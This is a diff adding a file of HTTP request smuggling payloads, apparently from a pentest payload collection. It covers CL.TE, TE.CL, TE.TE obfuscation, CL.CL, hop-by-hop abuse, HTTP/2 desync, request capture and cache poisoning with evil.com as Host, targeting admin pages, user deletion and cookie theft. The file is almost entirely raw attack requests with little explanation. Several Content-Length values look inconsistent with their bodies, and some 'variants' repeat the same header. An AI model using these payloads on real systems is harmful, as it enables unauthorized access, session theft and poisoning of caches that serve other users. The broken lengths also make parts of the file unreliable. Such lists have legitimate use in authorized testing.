@@ -1,0 +1,328 @@
+# ============================================================
+# HTTP Request Smuggling Payloads
+# ============================================================
+# Covers: CL.TE, TE.CL, TE.TE, CL.CL, Transfer-Encoding
+#         obfuscation, Hop-by-hop header abuse
+# ============================================================
+
+# ----------------------------------------------------------
+# CL.TE (Content-Length vs Transfer-Encoding: chunked)
+# ----------------------------------------------------------
+# CL.TE: Front-end uses Content-Length, back-end uses TE
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 13
+Transfer-Encoding: chunked
+
+0
+
+GET /admin HTTP/1.1
+
+
+# CL.TE - Simple variant
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 6
+Transfer-Encoding: chunked
+
+0
+
+G
+
+# CL.TE - RCE via smuggled request
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 44
+Transfer-Encoding: chunked
+
+0
+
+GET /admin/delete?user=admin HTTP/1.1
+
+
+# CL.TE - Cookie theft
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 58
+Transfer-Encoding: chunked
+
+0
+
+GET /?steal=true HTTP/1.1
+Cookie: session=stolen
+
+
+# ----------------------------------------------------------
+# TE.CL (Transfer-Encoding: chunked vs Content-Length)
+# ----------------------------------------------------------
+# TE.CL: Front-end uses TE, back-end uses CL
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 4
+Transfer-Encoding: chunked
+
+5c
+GPOST / HTTP/1.1
+Content-Length: 15
+
+0
+
+
+# TE.CL - Simple variant
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 4
+Transfer-Encoding: chunked
+
+5e
+POST / HTTP/1.1
+Content-Length: 5
+
+0
+
+
+# TE.CL - Admin access
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 4
+Transfer-Encoding: chunked
+
+71
+GET /admin HTTP/1.1
+Content-Length: 10
+
+0
+
+
+# ----------------------------------------------------------
+# TE.TE (Transfer-Encoding obfuscation)
+# ----------------------------------------------------------
+# Both use TE, but one can be tricked
+Transfer-Encoding: xchunked
+Transfer-Encoding: chunked
+Transfer-Encoding : chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+Transfer-Encoding:[tab]chunked
+[space]Transfer-Encoding: chunked
+%0d%0aTransfer-Encoding: chunked
+Transfer-Encoding: chunked\r\nTransfer-Encoding: identity
+
+# TE.TE - Header obfuscation variants
+Transfer-Encoding: chunked
+Transfer-encoding: chunked
+transfer-encoding: chunked
+TRANSFER-ENCODING: chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked, identity
+Transfer-Encoding: chunked, x
+Transfer-Encoding: chunked, chunked
+Transfer-Encoding: xchunked
+Transfer-Encoding: chunkedx
+Transfer-Encoding: chunked\x00
+Transfer-Encoding: chunked
+
+# ----------------------------------------------------------
+# CL.CL (Content-Length clash)
+# ----------------------------------------------------------
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 5
+Content-Length: 10
+
+GET /admi
+
+# ----------------------------------------------------------
+# HOP-BY-HOP HEADER ABUSE
+# ----------------------------------------------------------
+Connection: Transfer-Encoding, Content-Length
+Connection: TE
+Connection: Keep-Alive
+Connection: Proxy-Authorization
+Connection: Proxy-Authenticate
+Connection: X-Forwarded-For
+Connection: X-Real-IP
+Connection: X-Forwarded-Host
+
+# Hop-by-hop smuggling
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 23
+Connection: Transfer-Encoding
+Transfer-Encoding: chunked
+
+0
+
+GET /admin HTTP/1.1
+
+
+# ----------------------------------------------------------
+# TE.O (Transfer-Encoding obfuscation with HTTP/1.0)
+# ----------------------------------------------------------
+POST / HTTP/1.0
+Host: target.com
+Content-Length: 47
+Transfer-Encoding: chunked
+
+0
+
+POST /admin HTTP/1.1
+Content-Length: 10
+
+
+# ----------------------------------------------------------
+# HTTP/2 DESYNC (H2.TE, H2.CL)
+# ----------------------------------------------------------
+# H2 downgrade smuggling
+:method POST
+:path /
+:authority target.com
+content-length: 13
+transfer-encoding: chunked
+
+0
+
+GET /admin HTTP/1.1
+
+
+# H2 request splitting
+:method POST
+:path /
+:authority target.com
+content-length: 0
+transfer-encoding: chunked
+
+0
+
+GET /protected HTTP/1.1
+
+
+# ----------------------------------------------------------
+# REQUEST SMUGGLING VIA HEADER INJECTION
+# ----------------------------------------------------------
+POST / HTTP/1.1
+Host: target.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 97
+Transfer-Encoding: chunked
+
+0
+
+GET /404 HTTP/1.1
+X-Ignore: X
+
+# ----------------------------------------------------------
+# BLIND REQUEST SMUGGLING (TIME-BASED DETECTION)
+# ----------------------------------------------------------
+# CL.TE timing
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 13
+Transfer-Encoding: chunked
+
+0
+
+POST / HTTP/1.1
+
+
+# TE.CL timing
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 4
+Transfer-Encoding: chunked
+
+5c
+POST / HTTP/1.1
+Content-Length: 15
+
+0
+
+
+# ----------------------------------------------------------
+# REQUEST SMUGGLING - CAPTURE OTHER USERS' REQUESTS
+# ----------------------------------------------------------
+# Steal victim's request body
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 47
+Transfer-Encoding: chunked
+
+0
+
+POST /log HTTP/1.1
+Content-Length: 100
+
+
+# ----------------------------------------------------------
+# REQUEST SMUGGLING - WEB CACHE POISONING
+# ----------------------------------------------------------
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 57
+Transfer-Encoding: chunked
+
+0
+
+GET /poisoned HTTP/1.1
+Host: evil.com
+
+
+# ----------------------------------------------------------
+# REQUEST SMUGGLING - XSS VIA CACHE DECEPTION
+# ----------------------------------------------------------
+POST / HTTP/1.1
+Host: target.com
+Content-Length: 69
+Transfer-Encoding: chunked
+
+0
+
+GET /xss HTTP/1.1
+Host: evil.com
+X-Forwarded-Host: evil.com
+
+
+# ----------------------------------------------------------
+# CHUNKED ENCODING VARIANTS
+# ----------------------------------------------------------
+# RFC compliant chunked
+Transfer-Encoding: chunked
+# AWS ELB chunked
+Transfer-Encoding: chunked
+# Double chunked
+Transfer-Encoding: chunked, chunked
+# Obfuscated chunked
+Transfer-Encoding: xchunked
+Transfer-Encoding: chunkedx
+Transfer-Encoding:     chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked; x=test
+Transfer-Encoding: chunked; x
+Transfer-Encoding: [chunked]
+Transfer-Encoding: "chunked"
+Transfer-Encoding: \chunked
+Transfer-Encoding: c\hunked
+Transfer-Encoding: ch\unked
+Transfer-Encoding: chu\nked
+Transfer-Encoding: chun\ked
+Transfer-Encoding: chunk\ed
+Transfer-Encoding: chunke\d
+Transfer-Encoding: chunked\
+
+# ----------------------------------------------------------
+# MULTIPLE TRANSFER-ENCODING HEADERS
+# ----------------------------------------------------------
+Transfer-Encoding: chunked
+Transfer-Encoding: identity
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+Transfer-Encoding: chunked
